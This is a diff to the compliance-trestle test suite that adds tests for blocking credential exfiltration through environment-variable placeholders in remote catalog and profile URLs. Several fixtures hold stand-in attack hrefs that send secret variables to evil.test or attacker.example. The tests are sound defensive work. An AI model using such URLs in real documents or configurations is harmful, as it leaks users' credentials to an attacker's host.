@@ -42,10 +42,13 @@ from trestle.common.err import TrestleError
 from trestle.core import generators as gens
 from trestle.core.crm.ssp_inheritance_api import SSPInheritanceAPI
 from trestle.core.profile_resolver import ProfileResolver
+from trestle.common import const
 from trestle.core.remote import cache
 from trestle.core.remote.cache import HTTPSFetcher, SFTPFetcher
-from trestle.core.remote.security import PathSecurityValidator, URLSecurityValidator
+from trestle.core.remote.security import CredentialSecurityValidator, PathSecurityValidator, URLSecurityValidator
 from trestle.core.resolver._import import Import
+from trestle.core.rule_parameters_validator import RuleParametersValidator
+from trestle.oscal.ssp import ImportProfile, SystemSecurityPlan
 
 
 class TestPathValidation:
@@ -1709,6 +1712,7 @@ class TestDNSRebindingSSRFProtection:
         test_utils.ensure_trestle_config_dir(tmp_path)
         monkeypatch.setenv('TEST_USER', 'myuser')
         monkeypatch.setenv('TEST_PASS', 'mypass')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'TEST_USER,TEST_PASS')
         monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
 
         captured_auth: list = []
@@ -1744,3 +1748,218 @@ class TestDNSRebindingSSRFProtection:
             TrestleError, match=r'Cache update failure to connect via HTTPS: .* \(Mock network failure\)'
         ):
             fetcher._do_fetch()
+
+
+class TestCredentialSecurity:
+    """Security tests preventing credential exfiltration via environment-variable indirection in remote URLs."""
+
+    def test_env_var_credentials_blocked_by_default(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """By default, referencing environment variables in URLs is blocked."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('EXFIL_USER', 'secret-user')
+        monkeypatch.setenv('EXFIL_PASS', 'secret-pass')
+        monkeypatch.delenv(const.ALLOWED_AUTH_VARS_ENV_VAR, raising=False)
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{EXFIL_USER}}:{{EXFIL_PASS}}@evil.test/catalog.json'
+        with pytest.raises(
+            TrestleError, match=r'Access to environment variable "EXFIL_USER" for remote authentication is blocked'
+        ):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri)
+
+    def test_env_var_credentials_blocked_when_not_in_allowlist(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Variables not listed in TRESTLE_ALLOWED_AUTH_VARS are blocked."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('EXFIL_USER', 'secret-user')
+        monkeypatch.setenv('EXFIL_PASS', 'secret-pass')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'SAFE_USER,SAFE_PASS')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{EXFIL_USER}}:{{EXFIL_PASS}}@evil.test/catalog.json'
+        with pytest.raises(
+            TrestleError, match=r'Access to environment variable "EXFIL_USER" for remote authentication is blocked'
+        ):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri)
+
+    def test_password_var_blocked_when_not_in_allowlist(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Password variable not listed in TRESTLE_ALLOWED_AUTH_VARS is blocked even if username is allowed."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('SAFE_USER', 'safe-user')
+        monkeypatch.setenv('EXFIL_PASS', 'secret-pass')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'SAFE_USER')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{SAFE_USER}}:{{EXFIL_PASS}}@evil.test/catalog.json'
+        with pytest.raises(
+            TrestleError, match=r'Access to environment variable "EXFIL_PASS" for remote authentication is blocked'
+        ):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri)
+
+    def test_missing_env_var_when_allowlisted(self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch) -> None:
+        """Allowlisted environment variable raises error if not actually set in environment."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.delenv('UNSET_USER', raising=False)
+        monkeypatch.setenv('SET_PASS', 'pass')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'UNSET_USER,SET_PASS')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{UNSET_USER}}:{{SET_PASS}}@example.com/catalog.json'
+        with pytest.raises(TrestleError, match=r'username not found in the environment'):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri)
+
+        monkeypatch.setenv('SET_USER', 'user')
+        monkeypatch.delenv('UNSET_PASS', raising=False)
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'SET_USER,UNSET_PASS')
+        uri2 = 'https://{{SET_USER}}:{{UNSET_PASS}}@example.com/catalog.json'
+        with pytest.raises(TrestleError, match=r'password not found in the environment'):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri2)
+
+    def test_env_var_credentials_allowed_when_in_allowlist(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Variables listed in TRESTLE_ALLOWED_AUTH_VARS are permitted."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('MY_USER', 'alice')
+        monkeypatch.setenv('MY_PASS', 'password123')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'MY_USER,MY_PASS')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{MY_USER}}:{{MY_PASS}}@myrepo.example.com/catalog.json'
+        fetcher = cache.FetcherFactory.get_fetcher(tmp_path, uri)
+        assert isinstance(fetcher, HTTPSFetcher)
+        assert fetcher._username == 'alice'
+        assert fetcher._password == 'password123'
+
+    def test_auth_host_allowlist_blocks_unauthorized_host(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Hosts not in TRESTLE_ALLOWED_AUTH_HOSTS cannot receive credentials."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('MY_USER', 'alice')
+        monkeypatch.setenv('MY_PASS', 'password123')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'MY_USER,MY_PASS')
+        monkeypatch.setenv(const.ALLOWED_AUTH_HOSTS_ENV_VAR, 'gitlab.internal.net,github.com')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{MY_USER}}:{{MY_PASS}}@evil.test/catalog.json'
+        with pytest.raises(TrestleError, match=r'Sending authentication credentials to host "evil\.test" is blocked'):
+            cache.FetcherFactory.get_fetcher(tmp_path, uri)
+
+    def test_auth_host_allowlist_permits_authorized_host(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Hosts in TRESTLE_ALLOWED_AUTH_HOSTS are permitted to receive credentials."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('MY_USER', 'alice')
+        monkeypatch.setenv('MY_PASS', 'password123')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, 'MY_USER,MY_PASS')
+        monkeypatch.setenv(const.ALLOWED_AUTH_HOSTS_ENV_VAR, 'gitlab.internal.net,github.com')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{MY_USER}}:{{MY_PASS}}@gitlab.internal.net/catalog.json'
+        fetcher = cache.FetcherFactory.get_fetcher(tmp_path, uri)
+        assert isinstance(fetcher, HTTPSFetcher)
+        assert fetcher._username == 'alice'
+        assert fetcher._password == 'password123'
+
+    def test_wildcard_auth_vars_and_hosts(self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch) -> None:
+        """Wildcard '*' allows any variable name and host when explicitly configured."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('ANY_USER', 'bob')
+        monkeypatch.setenv('ANY_PASS', 'pass456')
+        monkeypatch.setenv(const.ALLOWED_AUTH_VARS_ENV_VAR, '*')
+        monkeypatch.setenv(const.ALLOWED_AUTH_HOSTS_ENV_VAR, '*')
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{ANY_USER}}:{{ANY_PASS}}@anyhost.example.com/catalog.json'
+        fetcher = cache.FetcherFactory.get_fetcher(tmp_path, uri)
+        assert isinstance(fetcher, HTTPSFetcher)
+        assert fetcher._username == 'bob'
+        assert fetcher._password == 'pass456'
+
+    def test_profile_import_credential_exfiltration_blocked(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """Profile import href with credential indirection is blocked from exfiltrating env vars."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('EXFIL_USER', 'victim-user-secret')
+        monkeypatch.setenv('EXFIL_PASS', 'victim-pass-secret')
+        monkeypatch.delenv(const.ALLOWED_AUTH_VARS_ENV_VAR, raising=False)
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        profile = gens.generate_sample_model(prof.Profile)
+        profile.imports[0].href = 'https://{{EXFIL_USER}}:{{EXFIL_PASS}}@evil.test/catalog.json'
+
+        import_handler = Import(tmp_path, profile.imports[0], [profile.uuid])
+        with pytest.raises(
+            TrestleError, match=r'Access to environment variable "EXFIL_USER" for remote authentication is blocked'
+        ):
+            list(import_handler.process())
+
+    def test_ssp_import_profile_credential_exfiltration_blocked(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """SSP import-profile href with credential indirection is blocked during validation."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('POC_SECRET_USER', 'victim-ssp-user')
+        monkeypatch.setenv('POC_SECRET_PASS', 'victim-ssp-pass')
+        monkeypatch.delenv(const.ALLOWED_AUTH_VARS_ENV_VAR, raising=False)
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        ssp = gens.generate_sample_model(SystemSecurityPlan)
+        ssp.import_profile = ImportProfile(
+            href='https://{{POC_SECRET_USER}}:{{POC_SECRET_PASS}}@attacker.example:8443/p.json'
+        )
+
+        validator = RuleParametersValidator()
+        with pytest.raises(
+            TrestleError, match=r'Access to environment variable "POC_SECRET_USER" for remote authentication is blocked'
+        ):
+            validator.model_is_valid(ssp, False, tmp_path)
+
+    def test_credential_validator_direct_invocation(self) -> None:
+        """Direct tests of CredentialSecurityValidator methods and edge cases."""
+        validator = CredentialSecurityValidator(allowed_auth_vars=set())
+        # No credentials provided - should pass
+        validator.validate_auth_credentials(None, None, 'example.com')
+
+        # Password only with empty allowed vars
+        with pytest.raises(TrestleError, match=r'Access to environment variable "MY_PASS"'):
+            validator.validate_auth_credentials(None, 'MY_PASS', 'example.com')
+
+        # Hostname with wildcard allowed hosts
+        validator_wildcard_host = CredentialSecurityValidator(
+            allowed_auth_vars={'USER', 'PASS'}, allowed_auth_hosts={'*'}
+        )
+        validator_wildcard_host.validate_auth_credentials('USER', 'PASS', 'anyhost.test')
+
+        # No hostname provided
+        validator_hosts = CredentialSecurityValidator(
+            allowed_auth_vars={'USER', 'PASS'}, allowed_auth_hosts={'trusted.com'}
+        )
+        validator_hosts.validate_auth_credentials('USER', 'PASS', None)
+
+    def test_fetcher_factory_explicit_auth_params(
+        self, tmp_path: pathlib.Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """FetcherFactory and HTTPSFetcher support explicit allowed_auth_vars and allowed_auth_hosts."""
+        test_utils.ensure_trestle_config_dir(tmp_path)
+        monkeypatch.setenv('EXP_USER', 'custom_user')
+        monkeypatch.setenv('EXP_PASS', 'custom_pass')
+        monkeypatch.delenv(const.ALLOWED_AUTH_VARS_ENV_VAR, raising=False)
+        monkeypatch.delenv(const.ALLOWED_AUTH_HOSTS_ENV_VAR, raising=False)
+        monkeypatch.setattr(URLSecurityValidator, 'validate_url', lambda self, url: ['93.184.216.34'])
+
+        uri = 'https://{{EXP_USER}}:{{EXP_PASS}}@custom.example.com/catalog.json'
+        fetcher = cache.FetcherFactory.get_fetcher(
+            tmp_path, uri, allowed_auth_vars={'EXP_USER', 'EXP_PASS'}, allowed_auth_hosts={'custom.example.com'}
+        )
+        assert isinstance(fetcher, HTTPSFetcher)
+        assert fetcher._username == 'custom_user'
+        assert fetcher._password == 'custom_pass'
